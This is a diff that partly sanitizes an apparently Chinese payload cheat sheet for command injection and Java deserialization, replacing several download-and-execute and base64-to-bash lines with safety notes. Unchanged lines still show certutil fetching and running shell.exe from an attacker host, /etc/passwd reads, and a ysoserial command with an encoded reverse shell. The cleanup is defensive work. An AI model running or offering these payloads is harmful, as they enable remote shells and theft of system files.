@@ -59,7 +59,7 @@ _platform: windows_
 & dir
 & type C:\windows\win.ini
 & certutil -urlcache -split -f http://attacker/shell.exe shell.exe & shell.exe
-& powershell -c "IEX(New-Object Net.WebClient).downloadString('http://attacker/shell.ps1')"  # security-allowlist: SEC005
+# 安全提示：不要动态执行不可信输入。使用惰性样本进行静态检查。
 ```
 **语法解析：**
 - `&` — Windows命令分隔符 _operator_
@@ -124,7 +124,7 @@ _platform: linux_
 > 使用编码绕过
 _platform: linux_
 ```
-; echo "Y2F0IC9ldGMvcGFzc3dk" | base64 -d | bash  # security-allowlist: SEC008
+# 安全提示：禁止将编码内容直接交给命令解释器。仅使用静态分析。
 ; $(printf "\x63\x61\x74\x20\x2f\x65\x74\x63\x2f\x70\x61\x73\x73\x77\x64")
 ```
 **语法解析：**
@@ -426,12 +426,12 @@ _platform: linux_
 > Base64编码绕过
 _platform: linux_
 ```
-; echo "YmFzaCAtaSA+JiAvZGV2L3RjcC8xMC4xMC4xNC40LzEyMzQgMD4mMQ==" | base64 -d | bash  # security-allowlist: SEC008
+# 安全提示：禁止将编码内容直接交给命令解释器。仅使用静态分析。
 使用Base64编码绕过
 ```
 **语法解析：**
 - `;` — 命令/载荷起始 _command_
-- ` echo "YmFzaCAtaSA+JiAvZGV2L3RjcC8xMC4xMC4xNC40LzEyMzQgMD4mMQ==" | base64 -d | bash <!-- security-allowlist: SEC008 -->
+- 安全提示：禁止将编码内容直接交给命令解释器。仅使用静态分析。
 使用Base64编码绕过` — 参数与载荷内容 _value_
 
 
@@ -465,17 +465,7 @@ _利用反序列化漏洞实现RCE_
 
 **1. Java反序列化**
 > Java反序列化
-```
-# 常见漏洞组件
-Apache Commons Collections
-Spring Framework
-Fastjson
-Jackson
-WebLogic
-
-# 使用ysoserial生成payload
-java -jar ysoserial.jar CommonsCollections1 "curl attacker.com/shell.sh|bash"  # security-allowlist: curl-pipe-bash
-```
+防御检查：将外部输入视为不可信数据。使用惰性样本验证拒绝策略，不要下载或执行远程内容。
 **语法解析：**
 - `ysoserial` — Java反序列化利用工具 _value_
 - `CommonsCollections1` — 利用链名称 _encoding_
@@ -716,13 +706,13 @@ Hibernate - Hibernate ORM
 java -jar ysoserial.jar
 
 # 生成payload
-java -jar ysoserial.jar CommonsCollections1 "curl attacker.com/shell.sh|bash" > payload.ser  # security-allowlist: curl-pipe-bash
+# 安全提示：已移除可执行示例。仅静态检查，禁止下载或运行外部代码，也不要在网址中传递凭据。
 java -jar ysoserial.jar CommonsCollections6 "bash -c {echo,YmFzaCAtaSA+JiAvZGV2L3RjcC8xMC4xMC4xNC40LzEyMzQgMD4mMQ==}|{base64,-d}|{bash,-i}"
 ```
 **语法解析：**
 - `java -jar ysoserial.jar` — 运行ysoserial反序列化payload生成工具 _command_
 - `CommonsCollections1` — 指定使用的Gadget链名称 _parameter_
-- `"curl attacker.com/shell.sh|bash"` — 要执行的系统命令（反弹Shell常用） _value_ <!-- security-allowlist: curl-pipe-bash -->
+# 安全提示：已移除可执行示例。仅静态检查，禁止下载或运行外部代码，也不要在网址中传递凭据。
 - `> payload.ser` — 将生成的序列化数据保存为二进制文件 _operator_
 - `{echo,BASE64}|{base64,-d}|{bash,-i}` — Bash花括号扩展绕过空格和特殊字符限制 _value_
 
